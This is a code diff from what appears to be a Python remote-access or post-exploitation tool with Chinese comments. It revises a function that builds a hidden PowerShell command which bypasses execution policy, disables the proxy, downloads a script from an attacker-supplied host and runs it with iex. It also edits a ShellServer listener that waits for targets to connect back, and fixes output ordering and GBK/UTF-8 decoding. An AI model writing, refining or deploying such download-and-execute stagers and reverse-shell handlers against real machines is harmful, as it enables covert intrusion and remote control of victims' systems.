@@ -94,8 +94,9 @@ def connect_command(host, http_port, path=SCRIPT_PATH):
         str: 可以直接走远程命令通道的一条命令。
     """
     return (
-        'powershell -w hidden -ExecutionPolicy Bypass -c "IEX(New-Object '
-        "Net.WebClient).DownloadString('http://%s:%d%s')\"" % (host, http_port, path)
+        'powershell -w hidden -ep Bypass -c "$c=[Net.WebClient]::new();'
+        "$c.Proxy=$null;iex($c.DownloadString('http://%s:%d%s'))\""
+        % (host, http_port, path)
     )
 
 
@@ -200,7 +201,12 @@ class ShellServer:
             self._push("正在 %s:%d 等待目标连回…" % (self.bind_ip, self._port))
             return self
         sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        if hasattr(socket, "SO_EXCLUSIVEADDRUSE"):
+            # 与原生 create_tcp_listener 一致：Windows 上独占绑定，
+            # 避免回退端口被其他进程复用抢占。
+            sock.setsockopt(socket.SOL_SOCKET, socket.SO_EXCLUSIVEADDRUSE, 1)
+        else:
+            sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
         try:
             sock.bind((self.bind_ip, self._port))
             # 目标可能重复下发连接命令，多留几个排队位，避免第二次连回被丢掉。
@@ -295,7 +301,13 @@ class ShellServer:
                 prefix = "\n连接已断开\n"
             self._native_prev_connected = connected
             self._native_prev_address = address
-            return prefix + data
+            with self._lock:
+                pending = "".join(self._output)
+                self._output.clear()
+            if new_session:
+                return pending + prefix + data
+            # 断开提示放在最后一批输出之后，与回退路径的入队顺序一致。
+            return pending + data + prefix
         with self._lock:
             data = "".join(self._output)
             self._output.clear()
@@ -459,11 +471,8 @@ class _StreamDecoder:
     """跨数据块解码目标输出：控制台默认 GBK，也兼容 UTF-8。
 
     多字节字符可能被 TCP 分块切断，块尾那几个字节要留到下一块再解，
-    否则半个汉字会被当成乱码替换掉。残留超过几个字节说明确实不是这种
-    编码，直接按 GBK 宽松解码，避免一直攒着不输出。
+    否则半个汉字会被当成乱码替换掉。
     """
-
-    MAX_PENDING = 8
 
     def __init__(self):
         self._pending = b""
@@ -484,12 +493,10 @@ class _StreamDecoder:
             except UnicodeDecodeError as error:
                 # 只有“块尾截断多字节字符”才留到下一块；中间的非法字节
                 # 说明该换下一种编码，不能把整块文本都判成 GBK。
-                truncated = error.reason in (
+                if error.reason in (
                     "unexpected end of data",
                     "incomplete multibyte sequence",
-                )
-                tail = len(buffer) - error.start
-                if truncated and tail <= self.MAX_PENDING:
+                ):
                     self._pending = buffer[error.start :]
                     prefix = buffer[: error.start]
                     return prefix.decode(encoding, errors="ignore") if prefix else ""
